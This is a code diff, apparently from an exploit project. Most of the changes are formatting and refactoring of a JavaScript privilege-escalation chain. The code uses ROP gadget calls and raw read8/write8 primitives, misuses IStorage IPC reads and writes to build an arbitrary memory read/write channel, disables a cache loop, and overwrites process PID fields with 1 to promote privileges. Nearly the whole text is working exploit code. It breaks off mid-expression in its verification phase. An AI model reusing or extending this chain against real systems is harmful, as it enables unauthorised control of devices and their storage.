@@ -33,10 +33,11 @@ export async function runPromotionStep(input) {
   let promotionOutcome = null;
   let promotionRestored = true;
   let workerStateSafe = input.workerStateSafe;
+
     // S20: Promote verified PID fields and test User content-storage access.
     // Retain the session and candidate handle only when the test succeeds.
-    if (addressReadVerified && rootStageVerified && verifiedIdentityTargets &&
-        domainSession && candidateHandle && addressPlan) {
+    if (hasPromotionPrerequisites(addressReadVerified, rootStageVerified,
+        verifiedIdentityTargets, domainSession, candidateHandle, addressPlan)) {
         promotionAttempted = true;
         promotionOutcome = await runPromotionAndUserStorageProbe({
             config, addressPlan, addressCopy, domainSession, candidateHandle,
@@ -46,9 +47,13 @@ export async function runPromotionStep(input) {
             readFsAddressBytes: helpers.readFsAddressBytes
         });
         addressCopy = promotionOutcome.addressCopy || addressCopy;
-        if (addressCopy && addressCopy.workerStateSafe === false)
+
+        if (addressCopy && addressCopy.workerStateSafe === false) {
             workerStateSafe = false;
+        }
+
         promotionRestored = !!promotionOutcome.restored;
+
         if (!promotionRestored &&
             !promotionOutcome?.promotionRetained &&
             !promotionOutcome?.promoted) {
@@ -92,52 +97,72 @@ export async function runPromotionAndUserStorageProbe(input) {
     // -- Helper: read an identity object via cache or retained endpoint ------
 
     async function readObject(field, stage, plan) {
-        if (retainedEndpointReady)
+        if (retainedEndpointReady) {
             return retainedReadMemory(field.object, field.objectSize, stage);
+        }
+
         var readPlan = plan || activePlan;
-        if (!readPlan || readPlan !== activePlan)
-            throw new Error(stage + " " + field.name +
-                " read refused: requested cache plan is not installed");
+
+        if (!readPlan || readPlan !== activePlan) {
+            throw new Error(stage + " " + field.name + " read refused: requested cache plan is not installed");
+        }
+
         var reply = await readFsAddressBytes({config, addressPlan: readPlan,
             candidateHandle, address: field.object, length: field.objectSize,
             outputBuf: readBuf});
-        if (!reply.ok)
+
+        if (!reply.ok) {
             throw new Error(stage + " " + field.name + " read failed: " +
                 reply.error);
+        }
+
         return reply.bytes;
     }
 
     // -- Helper: address-to-offset translation for writes --------------------
 
     function calculateWriteOffset(address, writePlan, stageName) {
-        if (!writePlan || !writePlan.lowerWindow)
+        if (!writePlan || !writePlan.lowerWindow) {
             throw new Error(stageName + " has no qualified address plan");
+        }
+
         var start = writePlan.lowerWindow.proposedStart;
         var end = writePlan.target + CONTROL_SIZE;
+
         if (!Number.isSafeInteger(address) || address < start ||
-            address + 8 > end)
+            address + 8 > end) {
             throw new Error(stageName + " is outside the qualified address window");
+        }
+
         var offset = BigInt(address) - BigInt(writePlan.addressBias);
+
         if (offset < 0n || offset + 8n > BigInt(writePlan.storageSize) ||
-            BigInt(writePlan.addressBias) + offset !== BigInt(address))
+            BigInt(writePlan.addressBias) + offset !== BigInt(address)) {
             throw new Error(stageName + " write offset is outside IStorage");
+        }
+
         var cycle = BigInt(writePlan.cycle || config.ROOT_CAPTURE_CHUNK);
         var alignedBlock = offset / BigInt(CONTROL_SIZE) *
             BigInt(CONTROL_SIZE);
-        if (cycle <= 0n || alignedBlock % cycle !== 0n)
-            throw new Error(stageName + " write offset is not in a " +
-                "qualified cache bucket: offset=0x" +
+
+        if (cycle <= 0n || alignedBlock % cycle !== 0n) {
+            throw new Error(stageName + " write offset is not in a " + "qualified cache bucket: offset=0x" +
                 offset.toString(16) + " aligned=0x" +
                 alignedBlock.toString(16) + " cycle=0x" +
                 cycle.toString(16));
+        }
+
         return {address: address, offset: offset,
             alignedBlock: alignedBlock, cycle: cycle};
     }
 
     function writeOffsetForAddress(address, plan, stageName) {
         var writePlan = plan || activePlan;
-        if (!writePlan || writePlan !== activePlan)
+
+        if (!writePlan || writePlan !== activePlan) {
             throw new Error(stageName + " write refused: no matching installed address plan");
+        }
+
         return calculateWriteOffset(address, writePlan, stageName);
     }
 
@@ -149,14 +174,20 @@ export async function runPromotionAndUserStorageProbe(input) {
             CONTROL_SIZE;
         var plan = CachePlan.buildLowerWindowPlan(target,
             addressPlan.storageSize, cycle, [observedBlock]);
+
         if (plan.addressBias + plan.readOffset !== target ||
-            Math.floor(plan.readOffset / CONTROL_SIZE) * CONTROL_SIZE % cycle !== 0)
+            Math.floor(plan.readOffset / CONTROL_SIZE) * CONTROL_SIZE % cycle !== 0) {
             throw new Error(stageName + " target plan failed address or bucket checks");
+        }
+
         plan.lowerWindow.qualification = "retained-memory bootstrap target";
         var headerCheck = helpers.checkAddressHeaderEncoding(plan.bytes,
             {savedHandle: addressCopy.savedHandle});
-        if (!headerCheck.ok)
+
+        if (!headerCheck.ok) {
             throw new Error(stageName + " target header encoding was rejected");
+        }
+
         // This is a pure range/offset check on a plan that has not been
         // installed yet. Actual writes still pass through writeOffsetForAddress,
         // which requires the exact plan to be active.
@@ -167,17 +198,25 @@ export async function runPromotionAndUserStorageProbe(input) {
     // -- Helper: install a cache plan via header copy ------------------------
 
     async function installPlan(plan, stageName) {
-        if (activePlan === plan) return;
-        if (!addressCopy || addressCopy.workerStateSafe === false)
+        if (activePlan === plan) {
+            return;
+        }
+
+        if (!addressCopy || addressCopy.workerStateSafe === false) {
             throw new Error(stageName + " refused: address-copy worker state is unsafe");
+        }
+
         // A failed/partial copy makes the active mapping unknown. Only a
         // successfully accepted header copy can authorize subsequent reads.
         activePlan = null;
         var installed = await helpers.installAddressHeader({...addressCopy,
             desiredBytes: plan.bytes, stageName});
         addressCopy = installed.addressCopy || addressCopy;
-        if (!installed.ok)
+
+        if (!installed.ok) {
             throw new Error(stageName + " cache-header copy was not qualified");
+        }
+
         activePlan = plan;
     }
 
@@ -185,13 +224,19 @@ export async function runPromotionAndUserStorageProbe(input) {
 
     async function readMappedMemory(address, length, stageName, plan) {
         var readPlan = plan || activePlan;
-        if (!readPlan || readPlan !== activePlan)
+
+        if (!readPlan || readPlan !== activePlan) {
             throw new Error(stageName + " read refused: no matching installed mapping");
+        }
+
         var reply = await helpers.readFsAddressBytes({config,
             addressPlan: readPlan, candidateHandle, address, length,
             outputBuf: readBuf});
-        if (!reply.ok)
+
+        if (!reply.ok) {
             throw new Error(stageName + " read failed: " + reply.error);
+        }
+
         return reply.bytes;
     }
 
@@ -205,7 +250,9 @@ export async function runPromotionAndUserStorageProbe(input) {
 
     function zeroBytes(length) {
         var bytes = new Array(length);
-        for (var i = 0; i < length; i++) bytes[i] = 0;
+        for (var i = 0; i < length; i++) {
+            bytes[i] = 0;
+        }
         return bytes;
     }
 
@@ -223,132 +270,197 @@ export async function runPromotionAndUserStorageProbe(input) {
 
     function hasOnlySafeCacheTail(bytes) {
         var tail = bytes.slice(0x30);
-        if (tail.length !== 0x570) return false;
+
+        if (tail.length !== 0x570) {
+            return false;
+        }
+
         var any = false;
-        for (var i = 0; i < tail.length; i++) any = any || !!tail[i];
-        if (!any) return true;
+        for (var i = 0; i < tail.length; i++) {
+            any = any || !!tail[i];
+        }
+
+        if (!any) {
+            return true;
+        }
+
         var start;
         var exactEightBytePath = false;
-        if (tail[0] === 0x41) start = 0;
-        else if (tail[0] === 0 && tail[1] === 0x41) start = 1;
-        else if (AnalysisBytes.toHex(tail, 0, 8) === "0000400100000000") {
+
+        if (tail[0] === 0x41) {
+            start = 0;
+        } else if (tail[0] === 0 && tail[1] === 0x41) {
+            start = 1;
+        } else if (AnalysisBytes.toHex(tail, 0, 8) === "0000400100000000") {
             start = 8;
             exactEightBytePath = true;
-        } else if (AnalysisBytes.toHex(tail, 0, 5) === "0000400100")
+        } else if (AnalysisBytes.toHex(tail, 0, 5) === "0000400100") {
             start = tail[5] === 0 ? 6 : 5;
-        else return false;
+        } else {
+            return false;
+        }
+
         var end = -1;
         for (var ti = start; ti < tail.length; ti++) {
-            if (tail[ti] === 0) { end = ti - start; break; }
+            if (tail[ti] === 0) {
+                end = ti - start;
+                break;
+            }
         }
-        if (end <= 0 || (exactEightBytePath && end !== 552)) return false;
+
+        if (end <= 0 || (exactEightBytePath && end !== 552)) {
+            return false;
+        }
+
         var slash = false;
         for (var pi = 0; pi < end; pi++) {
             var value = tail[start + pi];
-            if (value !== 0x41 && value !== 0x2F) return false;
-            if (value === 0x2F) slash = true;
+
+            if (value !== 0x41 && value !== 0x2F) {
+                return false;
+            }
+
+            if (value === 0x2F) {
+                slash = true;
+            }
         }
-        if (!slash) return false;
-        for (var zi = start + end; zi < tail.length; zi++)
-            if (tail[zi] !== 0) return false;
+
+        if (!slash) {
+            return false;
+        }
+
+        for (var zi = start + end; zi < tail.length; zi++) {
+            if (tail[zi] !== 0) {
+                return false;
+            }
+        }
         return true;
     }
+
+
 
     // -- Logical IStorage I/O (raw offset-based) -----------------------------
 
     async function logicalRead(offset, length, stageName) {
-        if (!Number.isSafeInteger(offset) || offset < 0 || length <= 0 ||
-            length > 0x4000 || offset + length > addressPlan.storageSize)
+        if (isInvalidLogicalRead(offset, length, addressPlan)) {
             throw new Error(stageName + " logical read is outside IStorage");
+        }
+
         call_rop(GADGET_MEMSET, readBuf, 0xA5n, BigInt(length));
         var reply = ipcStorageRead(candidateHandle, offset, length, readBuf);
-        if (reply.error !== 0 || reply.transport !== 0)
+
+        if (reply.error !== 0 || reply.transport !== 0) {
             throw new Error(stageName + " IStorage::Read transport=" +
                 hex32(reply.transport || 0) + " result=" + hex32(reply.error));
+        }
+
         var bytes = new Array(length);
-        for (var i = 0; i < length; i++)
+        for (var i = 0; i < length; i++) {
             bytes[i] = Number(read8(readBuf + BigInt(i)));
+        }
         return bytes;
     }
 
     async function logicalWrite(offset, bytes, stageName) {
-        if (!Number.isSafeInteger(offset) || offset < 0 ||
-            !bytes || bytes.length <= 0 || bytes.length > 0x4000 ||
-            offset + bytes.length > addressPlan.storageSize)
+        if (isInvalidLogicalWrite(offset, bytes, addressPlan)) {
             throw new Error(stageName + " logical write is outside IStorage");
+        }
+
         var allZero = true;
-        for (var i = 0; i < bytes.length; i++) allZero = allZero && bytes[i] === 0;
-        if (allZero) call_rop(GADGET_MEMSET, writeBuf, 0n, BigInt(bytes.length));
-        else for (var i = 0; i < bytes.length; i++)
-            write8(writeBuf + BigInt(i), BigInt(bytes[i]));
+        for (var i = 0; i < bytes.length; i++) {
+            allZero = allZero && bytes[i] === 0;
+        }
+
+        if (allZero) {
+            call_rop(GADGET_MEMSET, writeBuf, 0n, BigInt(bytes.length));
+        } else {
+            for (var i = 0; i < bytes.length; i++) {
+                write8(writeBuf + BigInt(i), BigInt(bytes[i]));
+            }
+        }
+
         var reply = ipcStorageWrite(candidateHandle, BigInt(offset),
             writeBuf, bytes.length);
-        if (reply.transport !== 0 || reply.error !== 0)
+
+        if (reply.transport !== 0 || reply.error !== 0) {
             throw new Error(stageName + " IStorage::Write transport=" +
                 hex32(reply.transport || 0) + " result=" + hex32(reply.error));
+        }
     }
 
     async function bootstrapWrite(address, bytes, plan, stageName) {
         var writePlan = plan || activePlan;
         var offset = BigInt(address) - BigInt(writePlan.addressBias);
         var within = offset % BigInt(CONTROL_SIZE);
-        if (writePlan !== activePlan || offset < 0n ||
-            within + BigInt(bytes.length) > BigInt(CONTROL_SIZE) ||
-            offset + BigInt(bytes.length) > BigInt(writePlan.storageSize) ||
-            address < writePlan.lowerWindow.proposedStart ||
-            address + bytes.length > writePlan.target + CONTROL_SIZE)
+
+        if (isInvalidBootstrapWrite(writePlan, activePlan, offset, within,
+            bytes, address, CONTROL_SIZE)) {
             throw new Error(stageName + " is outside the retained bootstrap block");
+        }
+
         var writeAt = writeOffsetForAddress(address, writePlan, stageName);
         await logicalWrite(Number(writeAt.offset), bytes, stageName);
         var observed = await readMappedMemory(address, bytes.length,
             stageName + " readback", writePlan);
-        if (!AnalysisBytes.equal(observed, bytes))
+
+        if (!AnalysisBytes.equal(observed, bytes)) {
             throw new Error(stageName + " readback differs");
+        }
     }
 
     // -- Retained two-bucket endpoint ----------------------------------------
 
     async function controlRead(offset, length) {
         if (!retainedEndpoint || offset < 0 ||
-            offset + length > retainedEndpoint.arrayLength)
+            offset + length > retainedEndpoint.arrayLength) {
             throw new Error("retained control read is outside its owned cache array");
+        }
+
         return logicalRead(offset, length, "retained control read");
     }
 
     async function controlWrite(offset, bytes) {
         if (!retainedEndpoint || offset < 0 ||
-            offset + bytes.length > retainedEndpoint.arrayLength)
+            offset + bytes.length > retainedEndpoint.arrayLength) {
             throw new Error("retained control write is outside its owned cache array");
+        }
+
         await logicalWrite(offset, bytes, "retained control write");
     }
 
     async function setRetainedPointer(address) {
         var state = retainedEndpoint;
-        if (!state || !state.canonical || !Number.isSafeInteger(address) ||
-            address < 0x100000000 || address >= 0x8000000000)
+
+        if (isInvalidRetainedPointerTarget(state, address)) {
             throw new Error("invalid retained pointer target");
+        }
+
         var entry = await controlRead(state.dataEntryOffset, 0x30);
-        if (AnalysisBytes.readU64LE(entry, 0) !== BigInt(state.dataOffset) ||
-            AnalysisBytes.readU64LE(entry, 8) !== 0x4000n ||
-            entry[0x10] !== 1 || entry[0x11] !== 1 || entry[0x12] !== 1 ||
-            AnalysisBytes.readU64LE(entry, 0x20) !== BigInt(state.pointer))
+
+        if (hasChangedRetainedDataDescriptor(entry, state)) {
             throw new Error("retained data descriptor changed");
+        }
+
         if (address !== state.pointer) {
             await controlWrite(state.dataEntryOffset + 0x20,
                 u64Bytes(BigInt(address)));
             var observed = await controlRead(state.dataEntryOffset + 0x20, 8);
-            if (!AnalysisBytes.equal(observed, u64Bytes(BigInt(address))))
+
+            if (!AnalysisBytes.equal(observed, u64Bytes(BigInt(address)))) {
                 throw new Error("retained pointer readback differs");
+            }
+
             state.pointer = address;
         }
     }
 
     async function retainedReadMemory(address, length, stageName) {
         var state = retainedEndpoint;
-        if (!state || !state.canonical || !Number.isSafeInteger(address) ||
-            address < 0x100000000 || address + length >= 0x8000000000 ||
-            !Number.isInteger(length) || length <= 0 || length > 0x600000)
+
+        if (isInvalidRetainedReadRange(state, address, length)) {
             throw new Error(stageName + " invalid retained-memory range");
+        }
+
         var parts = [];
         for (var at = 0; at < length; at += 0x4000) {
             await setRetainedPointer(address + at);
@@ -356,81 +468,85 @@ export async function runPromotionAndUserStorageProbe(input) {
                 Math.min(0x4000, length - at), stageName));
         }
         var result = [];
-        for (var pi = 0; pi < parts.length; pi++)
-            for (var bi = 0; bi < parts[pi].length; bi++)
+        for (var pi = 0; pi < parts.length; pi++) {
+            for (var bi = 0; bi < parts[pi].length; bi++) {
                 result.push(parts[pi][bi]);
+            }
+        }
         return result;
     }
 
     async function retainedWriteMemory(address, bytes, stageName) {
         var state = retainedEndpoint;
-        if (!state || !state.canonical || !Number.isSafeInteger(address) ||
-            !bytes || bytes.length <= 0 || bytes.length > 0x600000 ||
-            address < 0x100000000 || address + bytes.length >= 0x8000000000)
+
+        if (isInvalidRetainedWriteRange(state, address, bytes)) {
             throw new Error(stageName + " invalid retained-memory write range");
+        }
+
         for (var at = 0; at < bytes.length; at += 0x4000) {
             var part = bytes.slice(at, at + 0x4000);
             await setRetainedPointer(address + at);
             await logicalWrite(state.dataOffset, part, stageName);
             var observed = await logicalRead(state.dataOffset, part.length,
                 stageName + " readback");
-            if (!AnalysisBytes.equal(observed, part))
+
+            if (!AnalysisBytes.equal(observed, part)) {
                 throw new Error(stageName + " retained write readback differs");
+            }
         }
     }
 
     async function retainedWriteMemoryUnverified(address, bytes, stageName) {
         var state = retainedEndpoint;
-        if (!state || !state.canonical || !Number.isSafeInteger(address) ||
-            !bytes || bytes.length <= 0 || bytes.length > 0x100 ||
-            address < 0x100000000 || address + bytes.length >= 0x8000000000)
+
+        if (isInvalidUnverifiedRetainedWriteRange(state, address, bytes)) {
             throw new Error(stageName + " invalid unverified retained-memory write");
+        }
+
         await setRetainedPointer(address);
         await logicalWrite(state.dataOffset, bytes, stageName);
     }
 
     async function compareWriteFsMemory(address, expectedBefore,
             expectedAfter, stageName) {
-        if (!outcome.promoted || !retainedEndpointReady)
+        if (!outcome.promoted || !retainedEndpointReady) {
             throw new Error(stageName + " requires the verified elevated endpoint");
-        if (!Number.isSafeInteger(address) || !Array.isArray(expectedBefore) ||
-            !Array.isArray(expectedAfter) || expectedBefore.length === 0 ||
-            expectedBefore.length !== expectedAfter.length ||
-            expectedBefore.length > 0x100)
+        }
+
+        if (hasInvalidWriteSnapshots(address, expectedBefore, expectedAfter)) {
             throw new Error(stageName + " requires equal, bounded byte snapshots");
+        }
+
         var before = await retainedReadMemory(address, expectedBefore.length,
             stageName + " precondition");
-        if (!AnalysisBytes.equal(before, expectedBefore))
+
+        if (!AnalysisBytes.equal(before, expectedBefore)) {
             throw new Error(stageName + " precondition differs; no write issued");
+        }
+
         await retainedWriteMemory(address, expectedAfter, stageName);
         var after = await retainedReadMemory(address, expectedAfter.length,
             stageName + " readback");
-        if (!AnalysisBytes.equal(after, expectedAfter))
+
+        if (!AnalysisBytes.equal(after, expectedAfter)) {
             throw new Error(stageName + " exact readback differs");
+        }
+
         return {address, length: expectedAfter.length, verified: true};
     }
 
     async function installRetainedEndpoint(layout) {
-        if (!layout || !Number.isSafeInteger(layout.array) ||
-            !Number.isSafeInteger(layout.owner) ||
-            !Number.isSafeInteger(layout.captureStart) ||
-            !Number.isSafeInteger(layout.captureEnd) ||
-            !Array.isArray(layout.ownerBytes) || layout.ownerBytes.length !== 0x78)
+        if (isInvalidRetainedEndpointLayout(layout)) {
             throw new Error("no unique qualified retained cache array/owner pair");
+        }
+
         var array = layout.array;
         var owner = layout.owner;
-        if (array < 0x100000000 || array >= 0x8000000000 || array % 8 !== 0 ||
-            owner < 0x100000000 || owner >= 0x8000000000 || owner % 8 !== 0 ||
-            array < layout.captureStart || array + 0x5A0 > layout.captureEnd ||
-            owner < layout.captureStart || owner + 0x78 > layout.captureEnd ||
-            AnalysisBytes.readU64LE(layout.ownerBytes, 0x20) !==
-                BigInt(addressPlan.storageSize) ||
-            AnalysisBytes.readU64LE(layout.ownerBytes, 0x28) !== 0x4000n ||
-            AnalysisBytes.readU64LE(layout.ownerBytes, 0x48) !== BigInt(array) ||
-            AnalysisBytes.readU64LE(layout.ownerBytes, 0x50) !== 0x5A0n ||
-            AnalysisBytes.readU32LE(layout.ownerBytes, 0x58) !== 10 ||
-            AnalysisBytes.readU64LE(layout.ownerBytes, 0x60) !== 14n)
+
+        if (isInvalidRetainedEndpointStructure(
+            layout, addressPlan, array, owner)) {
             throw new Error("retained owner snapshot failed structural checks");
+        }
 
 
         var arrayPlan = buildTargetPlan(array, "retained cache array");
@@ -438,25 +554,21 @@ export async function runPromotionAndUserStorageProbe(input) {
         await installPlan(arrayPlan, "cache-retained-array");
         var before = await readMappedMemory(array, 0x5A0,
             "retained cache array snapshot", arrayPlan);
-        if (AnalysisBytes.readU64LE(before, 0) !==
-                AnalysisBytes.readU64LE(arrayPlan.bytes, 0) ||
-            AnalysisBytes.readU64LE(before, 8) !==
-                AnalysisBytes.readU64LE(arrayPlan.bytes, 8) ||
-            before[0x10] !== 0 ||
-            AnalysisBytes.readU64LE(before, 0x18) !== 0n ||
-            AnalysisBytes.readU64LE(before, 0x20) !== 0n ||
-            AnalysisBytes.readU64LE(before, 0x28) !== 0n ||
-            !hasOnlySafeCacheTail(before))
+
+        if (isInvalidRetainedCacheArraySnapshot(before, arrayPlan)) {
             throw new Error("retained bootstrap does not expose its recognized owned cache array");
+        }
 
         var dataOffset = 0x4000;
         var dataEntryOffset = 0x90;
         var scratchOffset = 0x5A0 - 0x18;
         var scratchAddress = array + scratchOffset;
         var originalScratch = before.slice(scratchOffset, scratchOffset + 16);
-        if (before.slice(0x30).some(Boolean))
+
+        if (before.slice(0x30).some(Boolean)) {
             await bootstrapWrite(array + 0x30, zeroBytes(0x5A0 - 0x30),
                 arrayPlan, "retained clear unused cache entries");
+        }
 
         // Verify the data channel works by writing/reading a scratch marker.
         var marker = [0x52, 0x45, 0x54, 0x41, 0x49, 0x4E, 0x45, 0x44,
@@ -468,21 +580,29 @@ export async function runPromotionAndUserStorageProbe(input) {
         var dataHeader = cacheEntry(dataOffset, scratchAddress);
         await bootstrapWrite(array + dataEntryOffset, dataHeader, arrayPlan,
             "retained data descriptor");
+
         if (!AnalysisBytes.equal(await logicalRead(dataOffset, 16,
-                "retained data channel proof"), marker))
+                "retained data channel proof"), marker)) {
             throw new Error("retained data descriptor did not read its scratch marker");
+        }
+
         await logicalWrite(dataOffset, secondMarker,
             "retained scratch data-channel write");
+
         if (!AnalysisBytes.equal(await readMappedMemory(scratchAddress, 16,
                 "retained scratch cross-channel readback", arrayPlan),
-                secondMarker))
+                secondMarker)) {
             throw new Error("retained data channel did not update the owned scratch marker");
+        }
+
         await logicalWrite(dataOffset, originalScratch,
             "retained scratch restoration");
+
         if (!AnalysisBytes.equal(await readMappedMemory(scratchAddress, 16,
                 "retained scratch restoration readback", arrayPlan),
-                originalScratch))
+                originalScratch)) {
             throw new Error("retained scratch bytes were not restored");
+        }
 
         // Retarget the data descriptor to the array itself for control access.
         await bootstrapWrite(array + dataEntryOffset + 0x20,
@@ -490,22 +610,27 @@ export async function runPromotionAndUserStorageProbe(input) {
             "retained control descriptor retarget");
         var releasedControl = await logicalRead(dataOffset, 0x30,
             "retained control channel proof");
+
         if (AnalysisBytes.readU64LE(releasedControl, 0) !==
                 AnalysisBytes.readU64LE(arrayPlan.bytes, 0) ||
             AnalysisBytes.readU64LE(releasedControl, 8) !==
-                AnalysisBytes.readU64LE(arrayPlan.bytes, 8))
+                AnalysisBytes.readU64LE(arrayPlan.bytes, 8)) {
             throw new Error("retained data channel did not reach its control descriptor");
+        }
+
         var canonicalDataHeader = cacheEntry(dataOffset, array);
         await logicalWrite(dataOffset, cacheEntry(0, array),
             "retained canonical control descriptor");
         var controlArray = await logicalRead(0, 0x5A0,
             "retained canonical control readback");
+
         if (AnalysisBytes.readU64LE(controlArray, 0) !== 0n ||
             AnalysisBytes.readU64LE(controlArray, 8) !== 0x4000n ||
             controlArray[0x10] !== 0 ||
             !AnalysisBytes.equal(controlArray.slice(dataEntryOffset,
-                dataEntryOffset + 0x30), canonicalDataHeader))
+                dataEntryOffset + 0x30), canonicalDataHeader)) {
             throw new Error("retained two-bucket descriptors are not canonical");
+        }
 
         retainedEndpoint = {array, owner, arrayLength: 0x5A0, dataOffset,
             dataEntryOffset, scratchOffset, pointer: array,
@@ -516,41 +641,42 @@ export async function runPromotionAndUserStorageProbe(input) {
         await setRetainedPointer(owner);
         var ownerBefore = await logicalRead(dataOffset, 0x78,
             "retained owner precondition");
-        if (AnalysisBytes.readU64LE(ownerBefore, 0x20) !==
-                BigInt(addressPlan.storageSize) ||
-            AnalysisBytes.readU64LE(ownerBefore, 0x28) !== 0x4000n ||
-            AnalysisBytes.readU64LE(ownerBefore, 0x48) !== BigInt(array) ||
-            AnalysisBytes.readU64LE(ownerBefore, 0x50) !== 0x5A0n ||
-            AnalysisBytes.readU32LE(ownerBefore, 0x58) !== 10 ||
-            AnalysisBytes.readU64LE(ownerBefore, 0x60) !== 14n)
+
+        if (isInvalidRetainedOwnerSnapshot(ownerBefore, addressPlan, array, 10)) {
             throw new Error("retained owner changed before cache-loop disable");
+        }
+
         await logicalWrite(dataOffset + 0x58, [0, 0, 0, 0],
             "retained cache-loop disable");
         var ownerAfter = await logicalRead(dataOffset, 0x78,
             "retained owner zero-count readback");
-        if (AnalysisBytes.readU64LE(ownerAfter, 0x20) !==
-                BigInt(addressPlan.storageSize) ||
-            AnalysisBytes.readU64LE(ownerAfter, 0x28) !== 0x4000n ||
-            AnalysisBytes.readU64LE(ownerAfter, 0x48) !== BigInt(array) ||
-            AnalysisBytes.readU64LE(ownerAfter, 0x50) !== 0x5A0n ||
-            AnalysisBytes.readU32LE(ownerAfter, 0x58) !== 0 ||
-            AnalysisBytes.readU64LE(ownerAfter, 0x60) !== 14n)
+
+        if (isInvalidRetainedOwnerSnapshot(ownerAfter, addressPlan, array, 0)) {
             throw new Error("retained cache-loop count did not read back as zero");
+        }
 
         // Final proof: scratch roundtrip after the cache loop is disabled.
         await setRetainedPointer(scratchAddress);
+
         if (!AnalysisBytes.equal(await logicalRead(dataOffset, 16,
-                "retained post-disable scratch read"), originalScratch))
+                "retained post-disable scratch read"), originalScratch)) {
             throw new Error("retained scratch changed after cache-loop disable");
+        }
+
         await logicalWrite(dataOffset, marker,
             "retained post-disable scratch write");
-        if (!AnalysisBytes.equal(await controlRead(scratchOffset, 16), marker))
+
+        if (!AnalysisBytes.equal(await controlRead(scratchOffset, 16), marker)) {
             throw new Error("retained control channel missed the post-disable scratch write");
+        }
+
         await logicalWrite(dataOffset, originalScratch,
             "retained post-disable scratch restore");
+
         if (!AnalysisBytes.equal(await controlRead(scratchOffset, 16),
-                originalScratch))
+                originalScratch)) {
             throw new Error("retained scratch restoration after disable differs");
+        }
 
         retainedEndpoint.ready = true;
         retainedEndpointReady = true;
@@ -559,33 +685,32 @@ export async function runPromotionAndUserStorageProbe(input) {
 
     async function retireRetainedEndpoint() {
         var state = retainedEndpoint;
-        if (!retainedEndpointReady || !state || !state.canonical ||
-            state.retired || (!outcome.restored && !outcome.promoted))
+
+        if (isInvalidRetainedEndpointState(
+            retainedEndpointReady, state, outcome)) {
             throw new Error("retained endpoint is not in a verified state");
+        }
 
         if (!outcome.restored) {
             for (const field of fields) {
                 var currentIdentity = await readObject(field,
                     "retained endpoint pre-retirement identity check");
+
                 if (!field.expectedPromotedBytes ||
                     !AnalysisBytes.equal(currentIdentity,
-                        field.expectedPromotedBytes))
-                    throw new Error(field.name +
-                        " changed before endpoint retirement");
+                        field.expectedPromotedBytes)) {
+                    throw new Error(field.name + " changed before endpoint retirement");
+                }
             }
         }
 
         await setRetainedPointer(state.owner);
         var owner = await logicalRead(state.dataOffset, 0x78,
             "retained owner retirement check");
-        if (AnalysisBytes.readU64LE(owner, 0x20) !==
-                BigInt(addressPlan.storageSize) ||
-            AnalysisBytes.readU64LE(owner, 0x28) !== 0x4000n ||
-            AnalysisBytes.readU64LE(owner, 0x48) !== BigInt(state.array) ||
-            AnalysisBytes.readU64LE(owner, 0x50) !== 0x5A0n ||
-            AnalysisBytes.readU32LE(owner, 0x58) !== 0 ||
-            AnalysisBytes.readU64LE(owner, 0x60) !== 14n)
+
+        if (isInvalidRetainedOwnerRetirementSnapshot(owner, addressPlan, state)) {
             throw new Error("retained owner no longer has the verified zero-count layout");
+        }
 
         state.ready = false;
         state.retired = true;
@@ -595,32 +720,34 @@ export async function runPromotionAndUserStorageProbe(input) {
     }
 
     try {
-        if (!domainSession || domainSession.rootObj !==
-                verifiedIdentityTargets.domainId || !candidateHandle ||
-            !addressPlan || !addressPlan.lowerWindow)
+        if (isInvalidPromotionProbePrerequisites(domainSession,
+            verifiedIdentityTargets, candidateHandle, addressPlan)) {
             throw new Error("the verified root, candidate IStorage, or address plan is unavailable");
+        }
 
         // -- Phase 1: Pre-write freshness validation -------------------------
         for (var i = 0; i < fields.length; i++) {
             var field = fields[i];
-            if (!field.beforeBytes ||
-                field.beforeBytes.length !== field.objectSize ||
-                !RootLayout.isCanonicalPointer(BigInt(field.object)) ||
-                field.pidOffset < 0 ||
-                field.pidOffset + 8 > field.objectSize ||
-                AnalysisBytes.readU64LE(field.beforeBytes,
-                    field.pidOffset) !== field.before)
+
+            if (hasInvalidIdentityFieldSnapshot(field)) {
                 throw new Error(field.name + " stored identity snapshot is inconsistent");
+            }
+
             for (var prior = 0; prior < i; prior++) {
                 var previous = fields[prior];
+
                 if (field.object < previous.object + previous.objectSize &&
-                    previous.object < field.object + field.objectSize)
+                    previous.object < field.object + field.objectSize) {
                     throw new Error(field.name + " overlaps the " +
                         previous.name + " identity object");
+                }
             }
             var current = await readObject(field, "pre-write");
-            if (!AnalysisBytes.equal(current, field.beforeBytes))
+
+            if (!AnalysisBytes.equal(current, field.beforeBytes)) {
                 throw new Error(field.name + " object changed since the original verification");
+            }
+
             field.expectedPromotedBytes = field.beforeBytes.slice();
             AnalysisBytes.writeU64LE(field.expectedPromotedBytes,
                 field.pidOffset, 1n);
@@ -634,15 +761,17 @@ export async function runPromotionAndUserStorageProbe(input) {
             var endpointField = fields[ei];
             var endpointRead = await readObject(endpointField,
                 "retained-endpoint freshness");
+
             if (!AnalysisBytes.equal(endpointRead,
-                    endpointField.beforeBytes))
-                throw new Error(endpointField.name +
-                    " object changed during retained endpoint installation");
+                    endpointField.beforeBytes)) {
+                throw new Error(endpointField.name + " object changed during retained endpoint installation");
+            }
         }
 
         // -- Phase 3: PID promotion writes -----------------------------------
         for (var wi = 0; wi < fields.length; wi++) {
             var target = fields[wi];
+
             if (target.before === 1n) {
                 continue;
             }
@@ -650,9 +779,11 @@ export async function runPromotionAndUserStorageProbe(input) {
             var pidAddress = target.object + target.pidOffset;
             var immediatelyBefore = await readObject(target,
                 "before " + target.name + " write");
+
             if (!AnalysisBytes.equal(immediatelyBefore,
-                    target.beforeBytes))
+                    target.beforeBytes)) {
                 throw new Error(target.name + " changed before its PID write");
+            }
 
             target.writeAttempted = true;
             await retainedWriteMemory(pidAddress, u64Bytes(1n),
@@ -666,11 +797,14 @@ export async function runPromotionAndUserStorageProbe(input) {
             var changedOffsets = [];
             for (var di = 0; di < after.length && changedOffsets.length < 8;
                 di++) {
-                if (after[di] !== target.beforeBytes[di])
+                if (after[di] !== target.beforeBytes[di]) {
                     changedOffsets.push("0x" + di.toString(16));
+                }
             }
-            if (!exactPromoted)
+
+            if (!exactPromoted) {
                 throw new Error(target.name + " write did not produce the exact expected object");
+            }
         }
 
         // -- Phase 4: Post-write verification --------------------------------
@@ -678,46 +812,56 @@ export async function runPromotionAndUserStorageProbe(input) {
             var verifiedField = fields[vi];
             var promotedRead = await readObject(verifiedField,
                 "promoted verification");
+
             if (!AnalysisBytes.equal(promotedRead,
                     verifiedField.expectedPromotedBytes) ||
                 AnalysisBytes.readU64LE(promotedRead,
